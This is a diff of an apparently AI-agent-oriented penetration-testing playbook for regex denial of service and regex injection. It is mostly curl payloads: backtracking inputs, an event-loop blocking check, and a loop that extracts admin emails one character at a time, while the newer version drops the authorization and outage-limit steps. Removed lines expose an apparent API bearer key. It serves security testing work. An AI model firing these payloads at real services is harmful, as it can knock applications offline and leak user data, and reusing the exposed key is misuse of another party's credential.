@@ -1,155 +1,205 @@
----
-name: regex-dos
-description: "Detect Regular Expression Denial of Service (ReDoS) via catastrophic backtracking in user-controlled input that reaches server-side regex engines."
----
-
-## When to use
-
-Use after loading the owning family playbook: [injection and SSRF family](../../injection-ssrf/SKILL.md).
-Apply when user input is processed by server-side regex (search, validation, filtering).
-Use when response times are measurable and a timing differential can confirm backtracking.
-Target parameters that accept patterns, search terms, email addresses, or URL fragments.
-Do not use for client-side-only regex or where input length is strictly capped below 20 characters.
-
-## Inputs
-
-- Authorization record naming target, environment, accounts, and test window.
-- Endpoint inventory of parameters processed by regex (search, filter, validate).
-- Baseline response times for normal-length inputs.
-- Known framework and language (Python re, Java Pattern, JavaScript RegExp, PHP preg).
-- Maximum input length accepted by each parameter.
-- An owned account for authenticated endpoints.
-- Rate-limit and WAF posture for the target.
-- Evidence storage with redaction rules.
+# Regular Expression DoS (ReDoS) / Regex Injection
 
 ## Recording Proxy
-
-All HTTP requests during testing MUST go through the recording proxy for L3 evidence capture:
-
-```bash
-curl -sS --proxy http://127.0.0.1:8788 \
-  --cacert /app/data/traffic/_ca/mitmproxy-ca-cert.pem \
-  -w "\nHTTP_STATUS:%{http_code} TIME:%{time_total}\n" \
-  -H "Authorization: Bearer TOKEN" \
-  "https://TARGET/api/endpoint"
-```
-
-Key flags:
-- `--proxy http://127.0.0.1:8788` — route through MITM recording proxy
-- `--cacert /app/data/traffic/_ca/mitmproxy-ca-cert.pem` — trust the proxy CA
-- `-w "\nHTTP_STATUS:%{http_code} TIME:%{time_total}\n"` — log status and timing
-- Maximum rate: 5 requests per second
+ALL attack traffic MUST go through the recording MITM proxy:
+`export http_proxy=http://127.0.0.1:8788 https_proxy=http://127.0.0.1:8788`
+Add `--cacert /app/data/traffic/_ca/mitmproxy-ca-cert.pem` to curl commands.
 
 ## HexBrain Intelligence
+```
+GET https://hexbrainai.com/api/v1/payloads?category=redos&limit=20
+Authorization: Bearer <hexbrain_api_key>
+```
+HexBrain calls go DIRECT (no recording proxy).
 
-Before testing, pull real-world ReDoS payloads and techniques:
+---
+
+## Overview
+
+Regular Expression Denial of Service (ReDoS) exploits catastrophic backtracking in regex
+engines. When a regex with nested quantifiers or overlapping alternation processes a
+specially crafted input, the matching time grows exponentially — a single request can
+lock a CPU core for minutes or hours, causing application-level DoS.
+
+Regex Injection occurs when user input is embedded into a regex pattern, allowing the
+attacker to control the regex itself — leading to ReDoS, information disclosure via
+blind regex matching, or logic bypass.
+
+## When to Use
+
+- Application uses regex for input validation (email, URL, phone number)
+- Search/filter functionality accepts regex patterns
+- User input is passed to regex match/test/exec functions
+- Application is Node.js (single-threaded — ReDoS blocks the event loop)
+- Error messages or docs mention regex-based validation
+
+## Phase 1 — Detect Regex Processing
 
 ```bash
-curl -sS -X POST "https://hexbrainai.com/api/v1/find_payloads" \
-  -H "Authorization: Bearer sk_ID0COdH7d3SUJFiqaRtATyyBuLawumLbsrVQpmgA" \
-  -H "Content-Type: application/json" \
-  -d '{"topic":"Regular Expression","limit":4}'
+# Test if input is used as regex pattern
+curl -s "$TARGET/api/search?q=test.*" | head -c 200
+curl -s "$TARGET/api/search?q=test%5B" 2>&1  # [ without ] = invalid regex
+# Error about invalid regex = user input used as regex pattern
+
+# Test for regex special characters causing errors
+curl -s "$TARGET/api/search?q=%28%28%28" -w "\n%{http_code}"  # (((
+curl -s "$TARGET/api/search?q=%5B%5B%5B" -w "\n%{http_code}"  # [[[
+curl -s "$TARGET/api/search?q=*" -w "\n%{http_code}"           # bare quantifier
+# 500 error or regex error message = regex injection point
 ```
 
-Search for real ReDoS reports on the target's stack:
+## Phase 2 — ReDoS via Catastrophic Backtracking
+
+### Evil Regex Patterns (when you can inject the regex)
+```bash
+# Classic evil regex: (a+)+$ matched against "aaaaaaaaaaaaaaaaX"
+# Exponential backtracking on non-matching input
+curl -s "$TARGET/api/search?pattern=(a%2B)%2B%24&input=aaaaaaaaaaaaaaaaaaaaX" \
+  --max-time 10 -w "\n%{time_total}"
+
+# Other evil patterns:
+# (a|aa)+$     — alternation overlap
+# (a|a?)+$     — optional overlap
+# (.*a){x}     — greedy + backreference (x > 10)
+# ([a-zA-Z]+)*$ — character class with Kleene star wrapper
+```
+
+### ReDoS Against Known Vulnerable Validation Patterns
+```bash
+# Email validation ReDoS (many regex implementations are vulnerable)
+# Common vulnerable pattern: ^([a-zA-Z0-9])(([\-.]|[_]+)?([a-zA-Z0-9]+))*(@)
+PAYLOAD=$(python3 -c "print('a' * 50 + '!')")
+curl -s "$TARGET/api/register" -d "email=$PAYLOAD" --max-time 15 -w "\nTime: %{time_total}s"
+
+# URL validation ReDoS
+PAYLOAD=$(python3 -c "print('http://' + 'a' * 50 + '!')")
+curl -s "$TARGET/api/submit" -d "url=$PAYLOAD" --max-time 15 -w "\nTime: %{time_total}s"
+
+# Compare timing: normal input vs evil input
+NORMAL_TIME=$(curl -s "$TARGET/api/register" -d "email=test@test.com" -w "%{time_total}" -o /dev/null)
+EVIL_TIME=$(curl -s "$TARGET/api/register" -d "email=$(python3 -c "print('a'*30+'!')")" --max-time 15 -w "%{time_total}" -o /dev/null)
+echo "Normal: ${NORMAL_TIME}s | Evil: ${EVIL_TIME}s"
+# 10x+ difference = ReDoS confirmed
+```
+
+## Phase 3 — Regex Injection Attacks
+
+### Information Disclosure via Blind Regex
+```bash
+# If the app uses user-supplied regex to filter/search data:
+# Extract data character by character using regex anchors
+
+# Does any user's email start with 'a'?
+curl -s "$TARGET/api/search?q=^a" -w "%{http_code}"
+# 200 with results = yes; 200 with empty = no
+
+# Extract email character by character
+for c in a b c d e f g h i j k l m n o p q r s t u v w x y z 0 1 2 3 4 5 6 7 8 9; do
+  COUNT=$(curl -s "$TARGET/api/search?q=^admin@${c}" | jq 'length')
+  [ "$COUNT" != "0" ] && echo "Match: $c"
+done
+```
+
+### Logic Bypass via Regex Injection
+```bash
+# If regex validates input and you can inject:
+# Inject .* to match anything
+curl -s "$TARGET/api/validate?pattern=.*"
+
+# Inject | for alternation (bypass allowlist)
+curl -s "$TARGET/api/process?allowed=safe_value|evil_value"
+
+# Null byte to terminate regex early (some languages)
+curl -s "$TARGET/api/search?q=valid%00(.*)"
+```
+
+## Phase 4 — Language-Specific Payloads
+
+### Node.js (highest impact — single-threaded event loop)
+```bash
+# Node.js regex blocks the ENTIRE event loop
+# A single request can DoS the whole application
+PAYLOAD=$(python3 -c "print('a' * 100 + 'X')")
+curl -s "$TARGET/api/validate" -d "input=$PAYLOAD" --max-time 30 &
+# While this runs, test if the application is unresponsive:
+sleep 2
+curl -s "$TARGET/health" --max-time 5 -w "%{http_code}"
+# Timeout or no response = event loop blocked = confirmed ReDoS
+```
+
+### Python
+```python
+# Python re module is vulnerable to backtracking
+# re2 (Google's RE2) is immune
+import re, time
+pattern = r'^(a+)+$'
+evil = 'a' * 30 + 'X'
+start = time.time()
+re.match(pattern, evil)
+print(f"Time: {time.time() - start}s")
+```
+
+### Java
+```bash
+# Java's Pattern class is vulnerable to backtracking
+# java.util.regex uses NFA by default
+# Same evil patterns apply
+```
+
+## Phase 5 — Validation
 
 ```bash
-curl -sS -X POST "https://hexbrainai.com/api/v1/search_reports" \
-  -H "Authorization: Bearer sk_ID0COdH7d3SUJFiqaRtATyyBuLawumLbsrVQpmgA" \
-  -H "Content-Type: application/json" \
-  -d '{"query":"ReDoS regex denial","limit":5}'
+# Timing-based confirmation through recording proxy
+# Step 1: Baseline timing
+BASELINE=$(curl -s "$TARGET/api/register" \
+  -d "email=normal@test.com" \
+  --proxy http://127.0.0.1:8788 \
+  --cacert /app/data/traffic/_ca/mitmproxy-ca-cert.pem \
+  -w "%{time_total}" -o /dev/null)
+
+# Step 2: Evil input timing
+EVIL=$(curl -s "$TARGET/api/register" \
+  -d "email=$(python3 -c "print('a'*25+'!')")" \
+  --proxy http://127.0.0.1:8788 \
+  --cacert /app/data/traffic/_ca/mitmproxy-ca-cert.pem \
+  --max-time 30 \
+  -w "%{time_total}" -o /dev/null)
+
+echo "Baseline: ${BASELINE}s | Evil: ${EVIL}s"
+# Exponential growth with input length = ReDoS
+
+# Step 3: Verify exponential growth (increase payload length)
+for len in 15 20 25 30; do
+  T=$(curl -s "$TARGET/api/register" \
+    -d "email=$(python3 -c "print('a'*$len+'!')")" \
+    --max-time 30 -w "%{time_total}" -o /dev/null)
+  echo "Length $len: ${T}s"
+done
+# Each +5 chars should roughly double the time
 ```
 
-## Procedure
+## Severity Classification
 
-1. **Identify regex-processed parameters.** Look for search, filter, validation, and pattern-match endpoints.
-2. **Establish timing baseline.** Send a normal 10-character input and record response time three times.
-3. **Test linear growth.** Send 20, 40, 80 character benign inputs and confirm linear time scaling.
-4. **Inject evil pattern — nested quantifiers.** Send `aaaaaaaaaaaaaaaaaaaaaaaaaaaaaa!` where the regex expects `(a+)+$`.
-5. **Inject evil pattern — alternation.** Send `aaaaaaaaaaaaaaaaaaaaaaaaaaaaaa!` targeting `(a|aa)+$`.
-6. **Inject evil pattern — greedy dot-star.** Send `aaaaaaaaaaaaaaaaaaa!` targeting `(.*a){20}`.
-7. **Inject email ReDoS.** Send `a]@a.aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa!` for email validation regex.
-8. **Inject URL ReDoS.** Send `http://aaaaaaaaaaaaaaaaaaaaaaaaaaaaaa.` for URL validation.
-9. **Measure timing differential.** Compare evil input time to baseline; >2x confirms backtracking.
-10. **Escalate length gradually.** Double input length and re-measure; exponential growth confirms ReDoS.
-11. **Test negative control.** Send same-length benign input and confirm normal timing.
-12. **Record the CPU impact.** Note if the response suggests thread blocking or timeout.
-13. **Cap at proof.** Stop once exponential timing is proven; do not cause sustained outage.
-14. **Trace the source.** Identify which regex pattern is vulnerable from error messages or docs.
-15. **Assess impact.** Determine if a single request can block a worker thread for >5 seconds.
-16. **Hand off.** Return to parent family, then to triage-validation.
-
-## Example Requests
-
-All requests MUST go through the recording proxy for evidence capture.
-
-### Timing baseline — normal input
-
-```bash
-curl -sS --proxy http://127.0.0.1:8788 --cacert /app/data/traffic/_ca/mitmproxy-ca-cert.pem \
-  -w "\nHTTP_STATUS:%{http_code} TIME:%{time_total}\n" \
-  "https://TARGET/api/search?q=normaltext"
-```
-
-### Nested quantifier ReDoS — (a+)+$
-
-```bash
-curl -sS --proxy http://127.0.0.1:8788 --cacert /app/data/traffic/_ca/mitmproxy-ca-cert.pem \
-  -w "\nHTTP_STATUS:%{http_code} TIME:%{time_total}\n" \
-  "https://TARGET/api/search?q=aaaaaaaaaaaaaaaaaaaaaaaaaaaaaa%21"
-```
-
-### Email validation ReDoS
-
-```bash
-curl -sS --proxy http://127.0.0.1:8788 --cacert /app/data/traffic/_ca/mitmproxy-ca-cert.pem \
-  -w "\nHTTP_STATUS:%{http_code} TIME:%{time_total}\n" \
-  -X POST -H "Content-Type: application/json" \
-  -d '{"email":"a]@a.aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa!"}' \
-  "https://TARGET/api/validate"
-```
-
-### JSON body — greedy dot-star ReDoS
-
-```bash
-curl -sS --proxy http://127.0.0.1:8788 --cacert /app/data/traffic/_ca/mitmproxy-ca-cert.pem \
-  -w "\nHTTP_STATUS:%{http_code} TIME:%{time_total}\n" \
-  -X POST -H "Content-Type: application/json" \
-  -d '{"pattern":"aaaaaaaaaaaaaaaaaaaaaaaaaaaa!"}' \
-  "https://TARGET/api/filter"
-```
-
-### URL validation ReDoS
-
-```bash
-curl -sS --proxy http://127.0.0.1:8788 --cacert /app/data/traffic/_ca/mitmproxy-ca-cert.pem \
-  -w "\nHTTP_STATUS:%{http_code} TIME:%{time_total}\n" \
-  -X POST -H "Content-Type: application/json" \
-  -d '{"url":"http://aaaaaaaaaaaaaaaaaaaaaaaaaaaaaa."}' \
-  "https://TARGET/api/check-url"
-```
-
-## Evidence requirements
-
-- Baseline timing for normal input (3 samples with mean and stddev).
-- Evil input timing showing >2x differential (exponential growth across lengths).
-- Negative control with same-length benign input at normal timing.
-- The specific parameter and endpoint affected.
-- Estimated maximum thread-blocking duration.
-- Screenshot or log of timeout if triggered.
-
-## Outputs and hand-off
-
-Produce a finding note with:
-- The vulnerable parameter and endpoint.
-- Timing evidence (baseline vs evil at 2+ lengths).
-- Negative control confirming the differential is regex-specific.
-- Estimated impact (thread blocking duration, concurrent request effect).
-
-Return to the owning [injection and SSRF family](../../injection-ssrf/SKILL.md), then always hand off to [triage validation](../../triage-validation/SKILL.md). Do not expand into sustained denial of service or resource exhaustion.
+| Finding | Severity |
+|---|---|
+| ReDoS on Node.js app (blocks event loop, full application DoS) | High |
+| ReDoS on multi-threaded app (blocks one worker/thread) | Medium |
+| ReDoS requiring very long input (>1000 chars) | Low |
+| Regex injection → blind data extraction | High |
+| Regex injection → validation bypass | Medium–High |
+| Regex error messages disclosing internal patterns | Low |
 
 ## References
 
-- OWASP Web Security Testing Guide: https://owasp.org/www-project-web-security-testing-guide/
-- PortSwigger Web Security Academy: https://portswigger.net/web-security
-- OWASP ReDoS: https://owasp.org/www-community/attacks/Regular_expression_Denial_of_Service_-_ReDoS
+- PayloadsAllTheThings: Regular Expression
+- OWASP: Regular Expression Denial of Service (ReDoS)
+- Snyk: ReDoS research and safe-regex tool
+- James Davis et al.: "The Impact of Regular Expression Denial of Service" (IEEE S&P 2018)
+
+## Handoff
+
+After confirming ReDoS/regex injection:
+- If full application DoS → document availability impact
+- If blind data extraction → chain with `information-disclosure`
+- If validation bypass → chain to underlying vuln class
+- Run `triage-validation` on the finding
